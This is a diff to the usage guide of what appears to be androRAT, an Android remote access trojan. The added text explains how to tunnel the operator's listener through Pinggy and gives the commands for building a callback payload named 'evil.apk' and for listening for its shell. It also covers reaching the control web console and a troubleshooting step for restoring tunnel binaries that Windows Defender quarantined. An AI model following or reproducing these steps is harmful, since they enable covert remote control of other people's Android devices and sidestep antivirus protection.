@@ -250,6 +250,22 @@ Alternatives:
 
 * `--tunnel pinggy` — zero install (stock ssh), but the free tier drops after
   **60 minutes** and gives you a new port each run (rebuild the APK then).
+  Two things to know:
+  * **Password prompt:** ssh asks `tcp@free.pinggy.io's password:` — type any
+    password (e.g. `pinggy`) and press Enter. The free tunnel does not verify
+    it, but you must type *something* before the server's ~30-second grace
+    timer closes the connection. (On Linux/macOS the tool answers this
+    automatically; on Windows it prints a reminder when the prompt appears.)
+  * **Skip the prompt with your Pinggy token (recommended):** sign up at
+    https://dashboard.pinggy.io → **Manage Tokens** (or use the token shown in
+    **Configure Tunnel**), then run
+    `python androRAT.py --build --tunnel pinggy --tunnel-token <TOKEN> -o evil.apk`.
+    The same token works in the dashboard's own command builder: pick tunnel
+    type **TCP**, local address `127.0.0.1:8000`, and copy the generated
+    command — run it in a second window and note the `tcp://host:port` it
+    prints, then build with
+    `python androRAT.py --build -i <host> -p <port> -o evil.apk` and listen
+    with `python androRAT.py --shell -i 0.0.0.0 -p 8000`.
 * Direct `-i <public IP> -p <port>` if your ISP gives you a real public IP
   with port forwarding on the router.
 
@@ -257,6 +273,12 @@ Read the “Understand the exposure” paragraph in the README before internet
 mode: the channel is plaintext and unauthenticated.
 
 ### 5.3 Web console
+
+**Opening it:** run any server command (`--build --tunnel ...` or
+`--shell ...`), watch for the line
+`[INFO] Web console at http://127.0.0.1:8787`, and open that URL in your
+browser on the same machine. Keep the terminal running — the console lives
+while the server does. If Windows Firewall asks on first run, click **Allow**.
 
 Every server run serves the console at `http://127.0.0.1:8787`:
 
@@ -351,6 +373,8 @@ Typed at `Interpreter:/>` (or the web console command bar):
 | Web console won’t load | bound to `127.0.0.1`, accessed remotely | `--web-host 0.0.0.0 --web-token <secret>` and use `?token=` |
 | `pyngrok not found` / `Run pip3 install -r requirements.txt` | outdated checkout from before the overhaul | `git pull` — the current server is stdlib-only and ngrok support is gone (see the Tunnels section) |
 | `bore did not report an endpoint ... could not connect to bore.pub:7835 ... timed out` | firewall/ISP blocking bore's control port (7835 outbound) | use `--tunnel pinggy` (ssh on port 443, rarely blocked), try another network (mobile hotspot is a quick test), or a different `--tunnel-port` |
+| `tcp@free.pinggy.io's password:` prompt, then `Connection closed by ... port 443` | the ssh login waits for a password and the server's grace timer (~30s) closed the connection | when the prompt appears, type any password (e.g. `pinggy`) and press Enter — or skip it entirely with `--tunnel-token <TOKEN>` |
+| Where is the web console? | it starts with the server | any server run prints `[INFO] Web console at http://127.0.0.1:8787` — open that URL in a browser (same machine); allow Python through Windows Firewall; use `--web-host 0.0.0.0 --web-token <secret>` to reach it from other devices |
 | Tunnel: `Failed - Virus detected` on `bore-*.zip` (Windows) | Defender false positive on unsigned tunnel binaries | Windows Security → Virus & threat protection → **Protection history** → the blocked item → **Actions → Restore** (official `ekzhang/bore` releases only), or skip the download with `--tunnel pinggy` |
 | Tunnel: `port already in use` (bore) | pinned public port taken | pick another `--tunnel-port` and rebuild |
 | Tunnel: device worked, then died | pinggy’s 60-minute limit | expected on pinggy; switch to bore |
